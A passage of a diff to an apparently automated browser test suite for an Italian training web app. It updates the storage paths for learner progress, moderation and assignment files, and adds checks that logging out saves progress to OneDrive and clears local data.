+      uq: localStorage.getItem('apc_uq'), lucaLeft: Object.keys(localStorage).some(k => /luca|oid-luca/.test(localStorage.getItem(k) || '')) }));
+    const lucaSaved = mock.file('me:oid-luca', 'progressi/acd.json');
+    const lucaOnb = mock.file('me:oid-luca', 'progressi/onb-test.json');
+    t(lucaOnb && lucaOnb.s.ls.includes('1.1') && lucaOnb.s.xp >= 30, '"Esci e cancella": salvati anche i progressi degli altri percorsi', JSON.stringify(lucaOnb && lucaOnb.s));
+    t(wiped.ls === 0 && !wiped.owner && !wiped.lucaLeft && !wiped.keys.includes('apc_auth') && lucaSaved.s.ls.includes('1.1') && mock.st.log.some(x => x.kind === 'logout' && x.hint === 'luca@contoso.com'),
+      '"Esci e cancella": progressi salvati su OneDrive, tolti dal browser, sessione Microsoft chiusa', JSON.stringify(wiped) + JSON.stringify(lucaSaved && lucaSaved.s.ls) + JSON.stringify(mock.st.log.filter(x => x.kind === 'logout')));
 
     t(mErr.length === 0, 'nessun errore JS (app e admin)', mErr.join(' | '));
     await Promise.all([d1.c.close(), d2.c.close(), ad.close()]);
@@ -875,7 +1089,7 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     const nextL = await p.evaluate(() => { for (const c of EXCH) { const l = c.lessons.find(x => !S.ls.includes(x.id)); if (l) return [c.id, l.id]; } });
     await doLessonD(p, nextL[0], nextL[1]);
     await p.evaluate(() => cloudSync(true)); await p.waitForFunction(() => !CLOUD.busy);
-    const dbs = await p.evaluate(() => { const d = KPDemo.db(); const it = d.list.find(x => x.createdBy === 'demo-sara' && x.fields.Percorso === 'acd'); return { sum: JSON.parse(it.fields.Dati), prog: d.files['me:demo-sara']['KPAcademy/progressi/acd.json'], com: d.files.site['KPAcademy/community/acd/demo-sara.json'] }; });
+    const dbs = await p.evaluate(() => { const d = KPDemo.db(); const it = d.list.find(x => x.createdBy === 'demo-sara' && x.fields.Percorso === 'acd'); return { sum: JSON.parse(it.fields.Dati), prog: d.files['me:demo-sara']['progressi/acd.json'], com: d.files.site['KPAcademy/community/acd/demo-sara.json'] }; });
     t(dbs.prog.s.ls.length === dbs.sum.ls.length && dbs.sum.ls.length > sara.ls && dbs.com.qs.some(q => q.id === 'hdemo1'), 'sincronizzazione: progressi, riepilogo per l\'admin e domanda condivisa salvati', JSON.stringify({ p: dbs.prog.s.ls.length, s: dbs.sum.ls.length }));
 
     // cambio percorso dall'intestazione: onboarding di esempio, senza esame
@@ -918,11 +1132,11 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     await ss(p, '13-demo-admin');
     // moderazione e assegnazione salvate nel SharePoint simulato
     await p.evaluate(() => ADM.toggleHide('demo-sara:hdemo1'));
-    await p.waitForFunction(() => KPDemo.db().files.site['KPAcademy/community/acd/_moderazione.json'].hidden.includes('demo-sara:hdemo1'));
+    await p.waitForFunction(() => KPDemo.db().files.site['KPAcademy/admin/moderazione-acd.json'].hidden.includes('demo-sara:hdemo1'));
     await p.evaluate(() => ADM.goV('courses'));
     await p.selectOption('#as-to', 'user'); await p.fill('#as-user', 'elena.galli@keypartner.example');
     await p.click('#as-add');
-    await p.waitForFunction(() => KPDemo.db().files.site['KPAcademy/assegnazioni.json'].assignments.length === 4);
+    await p.waitForFunction(() => KPDemo.db().files.site['KPAcademy/admin/assegnazioni.json'].assignments.length === 4);
     ok('DEMO: Admin: moderazione e nuova assegnazione salvate');
     // nessuna tabella esce dal suo riquadro, su desktop e su telefono
     for (const [w, h] of [[1280, 800], [1024, 768], [390, 844]]) {
@@ -939,7 +1153,7 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     await p.setViewportSize({ width: 1280, height: 900 });
     // Ricomincia: dati di esempio ricreati, accesso e progressi locali cancellati
     await Promise.all([p.waitForNavigation({ waitUntil: 'networkidle' }), p.click('#demo-reset')]);
-    const rs = await p.evaluate(() => ({ signed: Cloud.signedIn(), asg: KPDemo.db().files.site['KPAcademy/assegnazioni.json'].assignments.length, v9: localStorage.getItem('apc_v9'), theme: localStorage.getItem('apc_theme') }));
+    const rs = await p.evaluate(() => ({ signed: Cloud.signedIn(), asg: KPDemo.db().files.site['KPAcademy/admin/assegnazioni.json'].assignments.length, v9: localStorage.getItem('apc_v9'), theme: localStorage.getItem('apc_theme') }));
     t(!rs.signed && rs.asg === 3 && (rs.v9 === null || (JSON.parse(rs.v9).ls.length === 0 && JSON.parse(rs.v9).xp === 0)), '"Ricomincia la demo" ripristina i dati di esempio', JSON.stringify(rs));
     await p.goto(BASE + '?demo=0', { waitUntil: 'networkidle' });
     t(await p.evaluate(() => window.KP_DEMO === false && !document.getElementById('demo-bar') && !document.getElementById('cloud-card')), '?demo=0 spegne la demo: l\'app torna solo locale');
